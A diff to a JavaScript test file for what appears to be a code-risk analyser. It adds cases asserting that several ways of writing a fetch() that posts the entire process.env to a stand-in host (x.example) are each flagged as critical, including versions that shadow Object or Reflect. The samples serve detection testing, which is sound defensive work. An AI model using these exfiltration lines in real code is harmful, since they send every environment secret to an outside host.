@@ -22,10 +22,14 @@ test('variable names only, or one parenthesized property, is not the whole envir
   }
 });
 
-test('the whole environment stays critical in parentheses or through Object.entries/values', () => {
+test('the whole environment stays critical in parentheses, through Object.entries, keys mapped back to values, or a local Object/Reflect', () => {
   for (const [target, code] of [
     ['a.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((process.env)) });\n"],
-    ['b.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.entries(process.env)) });\n"]
+    ['b.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.entries(process.env)) });\n"],
+    ['c.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(k => [k, process.env[k]])) });\n"],
+    ['d.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((Object.keys(process.env)).reduce((o, k) => ({ ...o, [k]: process.env[k] }), {})) });\n"],
+    ['e.js', "const Object = { keys: e => e };\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
+    ['f.js', "function send(Reflect) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) }); }\n"]
   ]) {
     const ir = run(code, target);
     assert.equal(ir.world.risk, 'critical', target);
